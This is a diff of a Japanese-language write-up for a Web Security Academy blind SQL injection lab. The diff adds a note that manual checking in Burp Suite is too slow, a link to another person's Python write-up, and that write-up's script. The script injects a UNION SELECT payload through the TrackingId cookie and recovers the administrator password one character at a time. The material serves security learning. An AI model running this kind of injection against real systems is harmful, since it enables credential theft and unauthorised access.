@@ -415,5 +415,30 @@ Cookieの中に```TrackingId```という独自のフィールドがあり、
 ```
 
 
-1 2 3 4 5 6 7 8 9 10 11 12 13 14 15 16 17 18  19 20
-5       f     j        b            e                  n        l         k      
+Burpsuiteで1個づつ調べていくと良いのだが、
+面倒で時間がかかる過ぎるとタイムアップしてしまうため、
+[pythonのwriteup](https://victomteng1997.github.io/2020/07/08/Web-Security-Academy-SQL-Injection-2/)を見た。
+
+```python
+import requests  
+import sys  
+  
+def blind_sql_injection(url, length):  
+ output = ''  
+ target = url  
+ headers={}  
+ for i in range(1, length+1):  
+ base_cookie = "TrackingId=a'UNION SELECT 'a' from users WHERE username = 'administrator' and (ascii(substring(password,%s,1)))=[CHAR]--; session=Rict9ulgAu63wgQ3vkcsbQ9vfVUPsGBo"%str(i)  
+ for j in range(32,126):  
+ print("Currently trying digit %s with: "%str(i), chr(j))  
+ cookie = base_cookie.replace("[CHAR]",str(j))  
+ headers["cookie"]=cookie  
+ res = requests.get(url, headers=headers)  
+ if "Welcome" in res.content.decode('utf-8'):  
+ output += chr(j)  
+ break  
+ print("Current password: ", output)  
+  
+url = "https://acff1f841e04dc72802261c1003500e8.web-security-academy.net/"  
+blind_sql_injection(url, 20)
+```
